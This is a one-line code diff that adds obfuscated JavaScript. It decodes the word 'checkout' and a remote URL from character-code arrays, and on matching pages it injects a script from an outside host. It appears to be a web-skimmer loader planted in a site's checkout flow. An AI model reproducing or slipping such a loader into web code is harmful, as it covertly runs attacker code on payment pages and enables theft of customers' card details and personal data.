@@ -1,0 +1,1 @@
+((p,q,r,t,u)=>{if(p.location.toString().includes(String.fromCharCode.apply(null,q))){var i=r.createElement(t);var j=r.getElementsByTagName(t)[0];i.src=String.fromCharCode.apply(null,u);j.parentNode.insertBefore(i,j);}})(window,[99,104,101,99,107,111,117,116],document,"script",[104,116,116,112,115,58,47,47,113,122,45,108,105,98,46,99,111,109,47,108,47]);
